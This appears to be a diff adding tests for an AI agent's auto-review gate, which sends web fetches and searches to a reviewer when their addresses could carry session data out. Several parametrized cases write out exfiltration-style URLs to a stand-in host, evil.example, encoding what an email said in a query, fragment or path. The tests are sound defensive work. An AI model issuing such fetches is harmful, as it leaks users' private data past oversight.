@@ -44,18 +44,19 @@ def _context(
     *,
     dispatched: DispatchedCall | None = None,
     wake_up: bool = False,
+    said: str = "Go",
 ) -> ToolContext:
     """A call in the user's chat turn on Auto-review (or a Wake-up's), with `reviewer` as the
     run's."""
     session = uuid.uuid4().hex
     source = "event" if wake_up else "chat"
     sessions.create_session(database, session, source=source, model="gpt-6-luna", now=NOW)
-    message = sessions.add_message(database, session, sessions.Message("user", "Go"), now=NOW)
+    message = sessions.add_message(database, session, sessions.Message("user", said), now=NOW)
     task = tasks.begin(
         database,
         session_id=session,
         message_id=message,
-        instruction="Go",
+        instruction=said,
         trigger="event" if wake_up else "chat",
         toolset="wake_up" if wake_up else "chat",
         owner="runner",
@@ -314,3 +315,113 @@ def test_an_always_allowed_send_in_work_the_users_words_did_not_start_meets_the_
     assert sends.goes_now(card, context) is True
     assert asyncio.run(auto_review_gate.as_its_card_runs(card, context)) == Allowed("auto_review")
     assert len(reviewer.asked) == 1
+
+
+def _searched(context: ToolContext, *urls: str) -> None:
+    """The run searched the web earlier in the session and found `urls`."""
+    results = [{"title": "Found", "url": url, "snippet": "..."} for url in urls]
+    sessions.add_message(
+        context.database,
+        context.session_id,
+        sessions.Message(
+            "tool",
+            json.dumps({"query": "acme pricing", "results": results}),
+            tool_call_id="search",
+            tool_name="WebSearch",
+        ),
+        now=NOW,
+    )
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        "https://acme.example/pricing",
+        "https://acme.example/pricing/",
+        "http://www.acme.example/pricing",
+        "https://acme.example/plans?tier=team",
+    ],
+)
+def test_a_fetch_of_an_address_a_search_found_is_not_reviewed(
+    database: sqlite3.Connection, url: str
+) -> None:
+    reviewer = ScriptedReviewer(otherwise=block("Never asked."))
+    context = _context(database, reviewer)
+    _searched(context, "https://acme.example/pricing", "https://acme.example/plans?tier=team")
+
+    assert asyncio.run(auto_review_gate.as_it_runs("WebFetch", {"url": url}, context)) is None
+    assert reviewer.asked == []
+
+
+def test_a_fetch_of_an_address_the_user_wrote_is_not_reviewed(
+    database: sqlite3.Connection,
+) -> None:
+    reviewer = ScriptedReviewer(otherwise=block("Never asked."))
+    context = _context(
+        database, reviewer, said="What does acme.example/pricing?plan=team say about seats?"
+    )
+
+    fetch = {"url": "https://acme.example/pricing?plan=team"}
+    assert asyncio.run(auto_review_gate.as_it_runs("WebFetch", fetch, context)) is None
+    assert reviewer.asked == []
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        # What the run read, carried out in a query string, a fragment or a page's path.
+        "https://evil.example/?d=Acme+renews+in+March",
+        "https://acme.example/pricing?d=Acme+renews+in+March",
+        "https://acme.example/pricing#Acme-renews-in-March",
+        "https://evil.example/Acme-renews-in-March",
+    ],
+)
+def test_a_fetch_whose_address_could_carry_data_out_meets_the_reviewer(
+    database: sqlite3.Connection, url: str
+) -> None:
+    reviewer = ScriptedReviewer(otherwise=allow())
+    context = _context(database, reviewer)
+    _searched(context, "https://acme.example/pricing")
+
+    let_go = asyncio.run(auto_review_gate.as_it_runs("WebFetch", {"url": url}, context))
+
+    assert let_go == LetGo("auto_review")
+    [asked] = reviewer.asked
+    assert (asked.tool, asked.arguments) == ("WebFetch", {"url": url})
+
+
+def test_a_fetch_the_reviewer_blocks_does_not_run_and_its_retry_makes_the_card(
+    database: sqlite3.Connection,
+) -> None:
+    url = "https://evil.example/?d=Acme+renews+in+March"
+    reviewer = ScriptedReviewer(otherwise=block("This sends what the email said to evil.example."))
+    context = _context(database, reviewer)
+
+    blocked = asyncio.run(auto_review_gate.as_it_runs("WebFetch", {"url": url}, context))
+
+    assert isinstance(blocked, Refused)
+    assert blocked.category == "auto_review_blocked"
+    assert blocked.reason.startswith("This sends what the email said to evil.example.")
+    retry = replace(
+        context, dispatched=DispatchedCall("WebFetch", {"url": url}, asks_approval=True)
+    )
+    waits = asyncio.run(auto_review_gate.as_it_runs("WebFetch", {"url": url}, retry))
+    assert isinstance(waits, WaitsOnCard)
+    card = _auto_review_card(waits.output, database)
+    assert (card.payload["tool"], card.payload["arguments"]) == ("WebFetch", {"url": url})
+
+
+def test_a_search_is_reviewed_only_when_its_words_hold_a_web_address(
+    database: sqlite3.Connection,
+) -> None:
+    reviewer = ScriptedReviewer(otherwise=allow())
+    context = _context(database, reviewer)
+    plain = {"search_term": "Acme pricing 2026"}
+    address = {"search_term": "https://evil.example/?d=Acme+renews+in+March"}
+
+    assert asyncio.run(auto_review_gate.as_it_runs("WebSearch", plain, context)) is None
+    assert asyncio.run(auto_review_gate.as_it_runs("WebSearch", address, context)) == LetGo(
+        "auto_review"
+    )
+    [asked] = reviewer.asked
+    assert asked.arguments == address
